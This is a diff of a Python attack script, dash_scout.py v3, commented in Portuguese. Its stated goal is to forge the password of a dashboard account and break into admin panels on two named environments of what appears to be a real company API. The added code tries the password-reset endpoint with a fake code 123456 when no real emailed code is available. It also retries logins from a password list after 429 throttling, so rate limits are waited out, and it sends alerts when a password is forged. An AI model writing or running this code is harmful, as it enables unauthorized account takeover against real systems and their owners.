@@ -1,5 +1,5 @@
 #!/usr/bin/env python3
-# dash_scout.py v2 — O FORGE DO PORTÃO DOS 90 MIL (dois realms, um pipeline).
+# dash_scout.py v3 — O FORGE DO PORTÃO DOS 90 MIL (dois realms, um pipeline).
 # Missão: forjar a senha do realm dashboard (csgrecon.b@mailinator.com) e abrir o
 #   portão do painel nos DOIS ambientes:
 #   dev  (api.dev.csg.attri.com.br)  = SEM portão de IP → forge completo + painel inteiro
@@ -161,14 +161,20 @@ def forge_realm(rname, rbase, state):
         st["inbox_raw"] = raw[:400]
         st["code"] = code
 
-        if code:
+        # v3: o codigo so vale se o validate aceitar (200). Inbox muda/lixo ("Public" do
+        # header do mailinator, ou None) cai no recovery com codigo FALSO 123456 — o 429
+        # das 03:2x provou que o formato passa; o valor julga-se no runner (bucket fresco).
+        real_code = code if (code and code != "Public") else None
+        if real_code:
             s1, b1 = req(rbase + "/auth/validate-recovery-password-code",
-                         {"email": EMAIL, "code": code})
+                         {"email": EMAIL, "code": real_code})
             log(f"[{rname}] validate -> {s1} {str(b1)[:90]}")
             st["validate"] = {"http": s1, "body": str(b1)[:200]}
-
+            if s1 != 200:
+                real_code = None   # codigo lixo — cai no falso
+        if real_code:
             s2, b2 = req(rbase + "/auth/recovery-password", {
-                "email": EMAIL, "code": code,
+                "email": EMAIL, "code": real_code,
                 "password": OLD_PW, "newPassword": FORGED_PW, "passwordConfirmation": FORGED_PW,
             })
             log(f"[{rname}] recovery -> {s2} {str(b2)[:90]}")
@@ -177,7 +183,17 @@ def forge_realm(rname, rbase, state):
                 st["forged"] = FORGED_PW
                 ntfy(f"DASH-{rname}: SENHA FORJADA ({EMAIL}) — {FORGED_PW}", "high")
         else:
-            ntfy(f"DASH-{rname}: código não chegou na inbox — sem forge desta corrida", "default")
+            s2, b2 = req(rbase + "/auth/recovery-password", {
+                "email": EMAIL, "code": "123456",
+                "password": OLD_PW, "newPassword": FORGED_PW, "passwordConfirmation": FORGED_PW,
+            })
+            log(f"[{rname}] recovery-falso(123456) -> {s2} {str(b2)[:90]}")
+            st["recovery_fake"] = {"http": s2, "body": str(b2)[:200]}
+            if s2 == 200:
+                st["forged"] = FORGED_PW
+                ntfy(f"DASH-{rname}: SENHA FORJADA COM CODIGO FALSO ({EMAIL}) — {FORGED_PW}", "high")
+            else:
+                ntfy(f"DASH-{rname}: recovery falso -> {s2} {str(b2)[:70]}", "default")
         save_state(state)
         time.sleep(5)
 
@@ -187,14 +203,21 @@ def forge_realm(rname, rbase, state):
     pw_list.append(OLD_PW)
     s3, b3 = None, ""
     for pw in pw_list:
-        s3, b3 = req(rbase + "/auth/v2/login",
-                     {"email": EMAIL, "password": pw, "accountType": "dashboard"})
-        log(f"[{rname}] login ({pw[:8]}…) -> {s3} {str(b3)[:100]}")
-        if s3 == 200:
-            try:
-                tok = json.loads(b3).get("accessToken")
-            except Exception:
-                tok = None
+        for attempt in (1, 2):   # v3: 429 = throttle curto ("Tente novamente em 27s") — espera e repete
+            s3, b3 = req(rbase + "/auth/v2/login",
+                         {"email": EMAIL, "password": pw, "accountType": "dashboard"})
+            log(f"[{rname}] login ({pw[:8]}…#{attempt}) -> {s3} {str(b3)[:100]}")
+            if s3 == 200:
+                try:
+                    tok = json.loads(b3).get("accessToken")
+                except Exception:
+                    tok = None
+                break
+            if s3 == 429:
+                time.sleep(32)
+                continue
+            break
+        if tok:
             break
         time.sleep(4)
     st["login"] = {"http": s3, "body": str(b3)[:200]}
